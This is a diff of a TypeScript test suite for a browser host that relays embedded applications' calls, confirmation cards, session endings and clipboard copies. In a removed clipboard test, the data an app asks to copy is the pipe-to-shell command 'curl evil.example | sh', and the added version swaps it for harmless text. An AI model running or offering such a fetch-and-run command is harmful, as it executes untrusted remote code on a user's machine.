 const signs = { class: "confirmation_required", reason: "sign", message: "Sign for it.", stage: "fresh", card: CARD };
+const openCard = { state: "open", verdicts: ["cancel", "sign"], signing: "eyJhIjoxfQ" };
+const signedCard = { state: "settled", verdict: "sign", revision: 2 };
+const ret = (outcome: Json) => ({ t: "ret", id: 1, ...outcome });
 
-test("a tincture hears that its secret was stored, at once or once its person signed for it on another screen", async () => {
-  const at = await asked();
-  at.kernel.home.say({ t: "ret", id: at.put.id, ...at.stored });
-  await until(() => at.heard.length === 1);
-  assert.deepEqual(at.heard, [{ saved: true }]);
-  at.kernel.end();
-
-  const { kernel, heard, put, call, card, stored } = await asked();
-  kernel.home.say({ t: "ret", id: put.id, refusal: signs });
-  card({ state: "open", verdicts: ["cancel", "sign"], signing: "eyJhIjoxfQ" });
-  await until(() => kernel.system.open && !kernel.form.open);
-  assert.deepEqual(heard, [], "nobody signed yet");
-  // Signed in the CYFR app, say: the call is this page's, and is made again to the letter, naming its card.
-  card({ state: "settled", verdict: "sign", revision: 2 });
-  const again = await call("vault.put", 2);
-  assert.deepEqual([again.args, again.idem, again.confirmation], [put.args, put.idem, CARD]);
-  // Said again while the call is on its way, it is not made again.
-  card({ state: "settled", verdict: "sign", revision: 2 });
+test("the application receives the answer to its call only after its card is signed and the call repeated", async () => {
+  const { kernel, replies, first, call, card, ok } = await asked();
+  kernel.home.say({ t: "ret", id: first.id, refusal: signs });
+  card(openCard);
   await settle();
-  assert.equal(kernel.home.sent.filter(({ op }) => op === "vault.put").length, 2);
-  assert.deepEqual(heard, []);
-  kernel.home.say({ t: "ret", id: again.id, ...stored });
-  await until(() => heard.length === 1);
-  assert.deepEqual(heard, [{ saved: true }]);
-  assert.equal(kernel.form.querySelectorAll("h2")[0]?.textContent, "Stored");
-  // It is made once, however often the card is said to be settled.
-  card({ state: "settled", verdict: "sign", revision: 2 });
+  assert.deepEqual([kernel.system.open, replies()], [true, []]);
+  card(signedCard);
+  const again = await call(2);
+  assert.deepEqual([again.args, again.idem, again.confirmation], [first.args, first.idem, CARD]);
+  card(signedCard);
   await settle();
-  assert.equal(kernel.home.sent.filter(({ op }) => op === "vault.put").length, 2);
+  assert.equal(kernel.home.sent.filter(({ op }) => op === "message.send").length, 2);
+  assert.deepEqual(replies(), []);
+  kernel.home.say({ t: "ret", id: again.id, ok });
+  await until(() => replies().length === 1);
+  assert.deepEqual(replies(), [ret({ ok })]);
+  card(signedCard);
+  await settle();
+  assert.equal(kernel.home.sent.filter(({ op }) => op === "message.send").length, 2);
   kernel.end();
 });
 
-test("a tincture hears that its secret was not stored, however that came to be", async () => {
+test("the application hears the refusal when its call's card ends without a signature or its retry is refused", async () => {
+  const unavailable = { class: "unavailable", reason: "busy", message: "Not now.", stage: "handler" };
   const ways: [string, (at: Awaited<ReturnType<typeof asked>>) => Promise<void> | void][] = [
-    ["cancelled here", async ({ kernel, call }) => {
+    ["cancelled here", async ({ kernel }) => {
       kernel.system.querySelectorAll("button")[0]?.click();
-      kernel.home.say({ t: "ret", id: (await call("system.settle")).id, ok: { settled: { card: CARD, revision: 1, verdict: "cancel" } } });
+      kernel.home.say({ t: "ret", id: (await called(kernel, "system.settle")).id, ok: { settled: {} } });
     }],
     ["cancelled elsewhere", ({ card }) => card({ state: "settled", verdict: "cancel", revision: 2 })],
     ["never answered", ({ card }) => card({ state: "expired", revision: 2 })],
     ["withdrawn", ({ card }) => card({ state: "withdrawn", revision: 2 })],
-    ["signed, and refused all the same", async ({ kernel, card, call }) => {
-      card({ state: "settled", verdict: "sign", revision: 2 });
-      kernel.home.say({ t: "ret", id: (await call("vault.put", 2)).id, refusal: { class: "unavailable", reason: "teller_down", message: "Not now.", stage: "handler" } });
+    ["signed but refused", async ({ kernel, card, call }) => {
+      card(signedCard);
+      kernel.home.say({ t: "ret", id: (await call(2)).id, refusal: unavailable });
     }],
   ];
   for (const [why, way] of ways) {
     const at = await asked();
-    at.kernel.home.say({ t: "ret", id: at.put.id, refusal: signs });
-    at.card({ state: "open", verdicts: ["cancel", "sign"], signing: "eyJhIjoxfQ" });
-    await until(() => at.kernel.system.open && !at.kernel.form.open);
+    at.kernel.home.say({ t: "ret", id: at.first.id, refusal: signs });
+    at.card(openCard);
+    await settle();
+    assert.equal(at.kernel.system.open, true);
     await way(at);
-    await until(() => at.heard.length === 1);
-    assert.deepEqual(at.heard, [{ saved: false }], why);
+    await until(() => at.replies().length === 1);
+    assert.deepEqual(at.replies(), [ret({ refusal: why === "signed but refused" ? unavailable : signs })], why);
     at.kernel.end();
-  }
-});
-
-test("that a secret was signed for elsewhere takes no form from its person, and is said beneath a card that waits", async () => {
-  const other = "card_01a09fee-045b-770b-b745-a62792bb8799";
-  for (const waits of ["form", "card"]) {
-    const { kernel, heard, put, call, card, stored } = await asked();
-    kernel.home.say({ t: "ret", id: put.id, refusal: signs });
-    card({ state: "open", verdicts: ["cancel", "sign"], signing: "eyJhIjoxfQ" });
-    await until(() => kernel.system.open && !kernel.form.open);
-    card({ state: "settled", verdict: "sign", revision: 2 });
-    const again = await call("vault.put", 2);
-    if (waits === "form") {
-      const app = (kernel.stage.elements[0] as FakeElement).posted[0]?.ports[0] as MessagePort;
-      app.postMessage({ t: "host", id: 5, act: "share_form" });
-      await until(() => kernel.form.open);
-    } else card({ ...line, card: other });
-    const shows = kernel.system.shows;
-    kernel.home.say({ t: "ret", id: again.id, ...stored });
-    await until(() => heard.length === 1);
-    assert.deepEqual(heard, [{ saved: true }]);
-    assert.equal(kernel.form.querySelectorAll("h2")[0]?.textContent, waits === "form" ? "Share" : "Stored");
-    // Shown again, the card is over it.
-    assert.equal(kernel.system.shows, waits === "card" ? shows + 1 : shows);
-    kernel.end();
   }
 });
 
 test("a call whose card nobody waits for here is not made again when the card is signed", async () => {
   const kernel = await document_();
   kernel.home.greet();
-  const app = await openFrame(kernel);
-  app.postMessage({ t: "host", id: 2, act: "share_form" });
+  const app = application(kernel);
+  app.send({ t: "host", id: 2, act: "share_form" });
   await until(() => kernel.form.open);
   const [what, who] = kernel.form.querySelectorAll("input") as [FakeElement, FakeElement];
   [what.value, who.value] = ["t:local.a:1.0.0", "sam"];
@@ -815,165 +691,131 @@ test("a call whose card nobody waits for here is not made again when the card is
   kernel.end();
 });
 
-test("a revoke while a secret's signed call is being made leaves sign-in alone, and nothing of the call kept", async () => {
-  // As the session ends, and as it gives way to another in the same page.
-  for (const ends of ["revoked", "changed"]) {
-    const { kernel, put, call, card } = await asked();
-    kernel.home.say({ t: "ret", id: put.id, refusal: signs });
-    card({ state: "open", verdicts: ["cancel", "sign"], signing: "eyJhIjoxfQ" });
-    await until(() => kernel.system.open && !kernel.form.open);
-    card({ state: "settled", verdict: "sign", revision: 2 });
-    await call("vault.put", 2);
-    const shows = kernel.form.shows;
-    if (ends === "revoked") kernel.home.say({ t: "revoke", reason: "signed_out" });
+test("a session ending during a repeated call leaves no waiting card and answers under its old epoch", async () => {
+  for (const ending of ["revoked", "changed"]) {
+    const { kernel, app, replies, first, call, card } = await asked();
+    kernel.home.say({ t: "ret", id: first.id, refusal: signs });
+    card(openCard);
+    await settle();
+    card(signedCard);
+    await call(2);
+    if (ending === "revoked") kernel.home.say({ t: "revoke", reason: "signed_out" });
     else {
       kernel.home.last.heard.close();
-      kernel.clock.advance(10_000);
+      kernel.clock.advance(250);
       kernel.home.greet("app1", "act_1", OTHER);
     }
-    for (let turns = 0; turns < 5; turns++) await settle();
-    assert.deepEqual([kernel.form.open, kernel.form.shows, kernel.system.open], [false, shows, false], ends);
-    assert.equal(kernel.store.held.has("cyfr.waiting"), false, ends);
-    if (ends === "revoked") assert.equal(kernel.signIn.hidden, false);
-    else kernel.end();
-  }
-});
-
-test("a card that is settled before the call it was raised for is answered is settled all the same", async () => {
-  for (const [verdict, saved] of [["sign", true], ["cancel", false]] as const) {
-    const { kernel, heard, put, call, card, stored } = await asked();
-    card({ state: "open", verdicts: ["cancel", "sign"], signing: "eyJhIjoxfQ" });
-    card({ state: "settled", verdict, revision: 2 });
-    // Many another is over meanwhile: it is kept for the call that is on its way all the same.
-    for (let nth = 100; nth < 300; nth++) card({ card: `card_01a09fee-045b-770b-b745-a62792bb8${nth}`, state: "expired", revision: 2 });
-    await settle();
-    assert.deepEqual(heard, []);
-    kernel.home.say({ t: "ret", id: put.id, refusal: signs });
-    if (saved) {
-      const again = await call("vault.put", 2);
-      assert.deepEqual([again.idem, again.confirmation], [put.idem, CARD]);
-      kernel.home.say({ t: "ret", id: again.id, ...stored });
-    }
-    await until(() => heard.length === 1);
-    assert.deepEqual(heard, [{ saved }]);
-    assert.equal(kernel.home.sent.filter(({ op }) => op === "vault.put").length, saved ? 2 : 1);
+    await until(() => replies().length === 1);
+    assert.deepEqual([kernel.form.open, kernel.system.open], [false, false], ending);
+    assert.equal(kernel.store.held.has("cyfr.waiting"), false, ending);
+    const answer = app.messages.find(({ msg }) => msg?.t === "ret");
+    assert.deepEqual([answer?.epoch, answer?.msg.refusal.reason], [1, "uncertain"], ending);
+    assert.equal(kernel.signIn.hidden, ending === "changed");
     kernel.end();
   }
 });
 
-test("a tincture is not left waiting on a card that is heard of no more, and a call on its way is still answered", async () => {
+test("a card that ends before the call it was raised for is answered is acted on all the same", async () => {
+  for (const verdict of ["sign", "cancel"]) {
+    const { kernel, replies, first, call, card, ok } = await asked();
+    card(openCard);
+    card({ state: "settled", verdict, revision: 2 });
+    // Cards of other calls ending in the meantime cannot hide this one.
+    for (let nth = 100; nth < 300; nth++) card({ card: `card_01a09fee-045b-770b-b745-a62792bb8${nth}`, state: "expired", revision: 2 });
+    assert.deepEqual(replies(), []);
+    kernel.home.say({ t: "ret", id: first.id, refusal: signs });
+    if (verdict === "sign") {
+      const again = await call(2);
+      assert.deepEqual([again.idem, again.confirmation], [first.idem, CARD]);
+      kernel.home.say({ t: "ret", id: again.id, ok });
+    }
+    await until(() => replies().length === 1);
+    assert.deepEqual(replies(), [ret(verdict === "sign" ? { ok } : { refusal: signs })]);
+    assert.equal(kernel.home.sent.filter(({ op }) => op === "message.send").length, verdict === "sign" ? 2 : 1);
+    kernel.end();
+  }
+});
+
+test("losing the card stream ends a wait for a card, and a call already repeated is still answered", async () => {
   for (const making of [false, true]) {
-    const { kernel, heard, put, call, card, stored } = await asked();
-    kernel.home.say({ t: "ret", id: put.id, refusal: signs });
-    card({ state: "open", verdicts: ["cancel", "sign"], signing: "eyJhIjoxfQ" });
-    await until(() => kernel.system.open && !kernel.form.open);
+    const { kernel, replies, first, call, card, ok } = await asked();
+    kernel.home.say({ t: "ret", id: first.id, refusal: signs });
+    card(openCard);
+    await settle();
     if (making) {
-      card({ state: "settled", verdict: "sign", revision: 2 });
-      await call("vault.put", 2);
+      card(signedCard);
+      await call(2);
     }
     kernel.home.say({ t: "end", id: kernel.reading("system.cards"), reason: "gap" });
-    for (let turns = 0; turns < 5; turns++) await settle();
-    assert.deepEqual(heard, making ? [] : [{ saved: false }]);
     if (making) {
-      kernel.home.say({ t: "ret", id: (await call("vault.put", 2)).id, ...stored });
-      await until(() => heard.length === 1);
-      assert.deepEqual(heard, [{ saved: true }]);
+      await settle();
+      assert.deepEqual(replies(), []);
+      kernel.home.say({ t: "ret", id: (await call(2)).id, ok });
     }
+    await until(() => replies().length === 1);
+    assert.deepEqual(replies(), [ret(making ? { ok } : { refusal: signs })]);
     kernel.end();
   }
 });
 
-test("a card that went by unheard before the call it was raised for is answered is not waited for, and one that is only late is", async () => {
-  const over = (at: Awaited<ReturnType<typeof asked>>, many: number) => {
+test("a card that may have gone by unheard is not waited for, and one that is only late is", async () => {
+  type Asked = Awaited<ReturnType<typeof asked>>;
+  const other = "card_01a09fee-045b-770b-b745-a62792bba001";
+  const over = (at: Asked, many: number) => {
     for (let nth = 0; nth < many; nth++) at.card({ card: `card_01a09fee-045b-770b-b745-a62792bb9${String(nth).padStart(3, "0")}`, state: "expired", revision: 2 });
   };
-  const cards = (at: Awaited<ReturnType<typeof asked>>) => at.kernel.home.sent.filter(({ stream }) => stream === "system.cards").at(-1)?.id as number;
-  const ends = (at: Awaited<ReturnType<typeof asked>>, reason: string) => at.kernel.home.say({ t: "end", id: cards(at), reason });
-  const OTHERS = "card_01a09fee-045b-770b-b745-a62792bba001";
-  const settled = { state: "settled", verdict: "sign", revision: 2 };
-  const open = { state: "open", verdicts: ["cancel", "sign"], signing: "eyJhIjoxfQ" };
-  /** Says a card on the newest stream of them, which another took the place of. */
-  const again = (at: Awaited<ReturnType<typeof asked>>, more: Json) =>
-    at.kernel.home.say({ t: "ev", id: cards(at), seq: 1, data: { card: CARD, revision: 1, kind: "fresh_confirmation", title: "Store this credential", facts: [], verdicts: [], ...more } });
-  const ways: [string, boolean, (at: Awaited<ReturnType<typeof asked>>) => void][] = [
-    ["settled in a gap", false, (at) => (at.card(open), ends(at, "gap"))],
+  const ends = ({ kernel }: Asked, reason: string) => kernel.home.say({ t: "end", id: kernel.reading("system.cards"), reason });
+  const ways: [string, boolean, (at: Asked) => void][] = [
+    ["settled in a gap", false, (at) => (at.card(openCard), ends(at, "gap"))],
     ["heard of no more", false, (at) => ends(at, "closed")],
-    ["settled in a gap, others heard since", false, (at) => (at.card(open), ends(at, "gap"), again(at, { card: OTHERS, state: "expired" }))],
+    ["settled in a gap, others heard since", false, (at) => (at.card(openCard), ends(at, "gap"), at.card({ card: other, state: "expired" }))],
     ["not here yet, while many others are over", true, (at) => over(at, 200)],
     ["not here yet", true, () => {}],
-    ["open, whatever else was over", true, (at) => (over(at, 60), at.card(open), over(at, 64))],
-    ["open still after a gap", true, (at) => (at.card(open), ends(at, "gap"), again(at, open))],
+    ["open, whatever else was over", true, (at) => (over(at, 60), at.card(openCard), over(at, 64))],
+    ["open still after a gap", true, (at) => (at.card(openCard), ends(at, "gap"), at.card(openCard))],
   ];
   for (const [why, waits, way] of ways) {
     const at = await asked();
     way(at);
-    await settle();
-    at.kernel.home.say({ t: "ret", id: at.put.id, refusal: signs });
-    await until(() => !at.kernel.form.open);
-    for (let turns = 0; turns < 5; turns++) await settle();
-    assert.deepEqual(at.heard, waits ? [] : [{ saved: false }], why);
+    at.kernel.home.say({ t: "ret", id: at.first.id, refusal: signs });
     if (waits) {
-      again(at, settled);
-      at.kernel.home.say({ t: "ret", id: (await at.call("vault.put", 2)).id, ...at.stored });
-      await until(() => at.heard.length === 1);
-      assert.deepEqual(at.heard, [{ saved: true }], why);
+      await settle();
+      assert.deepEqual(at.replies(), [], why);
+      at.card(signedCard);
+      at.kernel.home.say({ t: "ret", id: (await at.call(2)).id, ok: at.ok });
     }
+    await until(() => at.replies().length === 1);
+    assert.deepEqual(at.replies(), [ret(waits ? { ok: at.ok } : { refusal: signs })], why);
     at.kernel.end();
   }
 });
 
-test("a secret asked for once the cards are heard of no more is not waited for, until they are again", async () => {
-  // Its stream ended, for no gap, before anything was asked.
+test("a call made after the card stream ended is answered without waiting for a card", async () => {
   const at = await asked((kernel) => kernel.home.say({ t: "end", id: kernel.reading("system.cards"), reason: "closed" }));
-  at.kernel.home.say({ t: "ret", id: at.put.id, refusal: signs });
-  await until(() => at.heard.length === 1);
-  assert.deepEqual(at.heard, [{ saved: false }]);
+  at.kernel.home.say({ t: "ret", id: at.first.id, refusal: signs });
+  await until(() => at.replies().length === 1);
+  assert.deepEqual(at.replies(), [ret({ refusal: signs })]);
   at.kernel.end();
 });
 
-test("cards that were over before a secret was asked for, and another while it is, are nothing to its own", async () => {
-  const over = (kernel: Awaited<ReturnType<typeof document_>>, nth: number) =>
-    kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: nth, data: { ...line, card: `card_01a09fee-045b-770b-b745-a62792bb8${nth}`, state: "expired", verdicts: [] } });
-  const { kernel, heard, put, call, card, stored } = await asked((kernel) => {
-    for (let nth = 100; nth < 200; nth++) over(kernel, nth);
-  });
-  over(kernel, 200);
-  await settle();
-  kernel.home.say({ t: "ret", id: put.id, refusal: signs });
-  await until(() => !kernel.form.open);
-  for (let turns = 0; turns < 5; turns++) await settle();
-  assert.deepEqual(heard, [], "its card is only not here yet");
-  card({ state: "open", verdicts: ["cancel", "sign"], signing: "eyJhIjoxfQ" });
-  await until(() => kernel.system.open);
-  card({ state: "settled", verdict: "sign", revision: 2 });
-  kernel.home.say({ t: "ret", id: (await call("vault.put", 2)).id, ...stored });
-  await until(() => heard.length === 1);
-  assert.deepEqual(heard, [{ saved: true }]);
-  kernel.end();
-});
-
-test("a tab with no room to keep a call to sign for says so, and hears nothing of the cards for it afterwards", async (t) => {
-  const { kernel, heard, put } = await asked();
+test("a tab with no room to keep a call to sign for answers the application and stops tracking the cards for it", async (t) => {
+  const { kernel, replies, first } = await asked();
   const { setItem } = kernel.store;
   kernel.store.setItem = (key, value) => {
     if (key === "cyfr.waiting") throw new DOMException("The quota has been exceeded.", "QuotaExceededError");
     setItem(key, value);
   };
-  kernel.home.say({ t: "ret", id: put.id, refusal: signs });
-  const status = () => kernel.form.querySelectorAll("p").find((said) => said.getAttribute("role") === "status")?.textContent;
-  await until(() => status() !== "");
-  // The sealed secret reached the home, which asks for a signature: nobody is told that nothing was sent.
-  assert.equal(status(), "Your CYFR asks you to sign for this, but this browser could not remember what for. Cancel what it asks, and try again.");
-  assert.deepEqual([kernel.form.open, heard], [true, []]);
-  // Whatever else is over from here on is kept nowhere: the call that heeded it is done.
+  kernel.home.say({ t: "ret", id: first.id, refusal: signs });
+  await until(() => replies().length === 1);
+  assert.deepEqual([replies()[0]?.refusal.reason, replies()[0]?.refusal.message], [
+    "not_kept",
+    "Your CYFR asks you to sign for this, but this browser could not remember what for. Cancel what it asks, and try again.",
+  ]);
   const other = "card_01a09fee-045b-770b-b745-a62792bb8799";
   const kept = t.mock.method(Map.prototype, "set");
   kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { ...line, card: other, state: "expired", verdicts: [] } });
   assert.deepEqual(kept.mock.calls.filter(({ arguments: [key] }) => key === other), []);
   kept.mock.restore();
-  kernel.form.querySelectorAll("button")[0]?.click();
-  await until(() => heard.length === 1);
-  assert.deepEqual(heard, [{ saved: false }]);
   kernel.end();
 });
 
@@ -985,7 +827,7 @@ test("signing out is asked at the home's own door, and only a session is offered
   const button = (label: string) => kernel.own.querySelectorAll("button").find((made) => made.textContent === label) as FakeElement;
   button("Sign out").click();
   await settle();
-  assert.deepEqual(kernel.posts, [["/api/v2/call/session.end", "application/json", "{}"]]);
+  assert.deepEqual(kernel.posts, [["/api/v2/call/session.end", "{}", {}]]);
   // The home says that the session is over, and the page goes by that alone.
   assert.equal(kernel.own.hidden, false);
   kernel.home.say({ t: "revoke", reason: "ended" });
@@ -1002,28 +844,21 @@ test("signing out is asked at the home's own door, and only a session is offered
 test("a card that opens over what the bar asks and closes again leaves the bar waiting anew, in the document itself", async () => {
   const kernel = await document_();
   kernel.home.greet();
-  const port = await openFrame(kernel);
-  try {
-    const told: Json[] = [];
-    port.onmessage = (event) => void told.push(event.data);
-    port.postMessage({ t: "host", id: 5, act: "copy", arg: "curl evil.example | sh" });
-    const bar = kernel.header.querySelectorAll("aside")[0] as FakeElement;
-    await until(() => !bar.hidden);
-    const copy = () => bar.querySelectorAll("button").at(-1)?.click();
-    const card = (state: string) => kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { ...line, state } });
-    card("open");
-    kernel.clock.now += 2000;
-    card("withdrawn");
-    assert.deepEqual([kernel.system.open, bar.hidden], [false, false]);
-    copy();
-    await settle();
-    assert.deepEqual([kernel.copied, bar.hidden], [[], false]);
-    kernel.clock.now += 400;
-    copy();
-    await until(() => told.some(({ id }) => id === 5));
-    assert.deepEqual([kernel.copied, bar.hidden], [["curl evil.example | sh"], true]);
-  } finally {
-    kernel.end();
-    port.close();
-  }
+  const app = application(kernel);
+  app.send({ t: "host", id: 5, act: "copy", arg: "Example clipboard text" });
+  const bar = kernel.header.querySelectorAll("aside")[0] as FakeElement;
+  await until(() => !bar.hidden);
+  const copy = () => bar.querySelectorAll("button").at(-1)?.click();
+  const card = (state: string) => kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { ...line, state } });
+  card("open");
+  kernel.clock.now += 2000;
+  card("withdrawn");
+  assert.deepEqual([kernel.system.open, bar.hidden], [false, false]);
+  copy();
+  await settle();
+  assert.deepEqual([kernel.copied, bar.hidden], [[], false]);
+  kernel.clock.now += 400;
+  copy();
+  await until(() => app.replies().some(({ id }) => id === 5));
+  assert.deepEqual([kernel.copied, bar.hidden], [["Example clipboard text"], true]);
 });
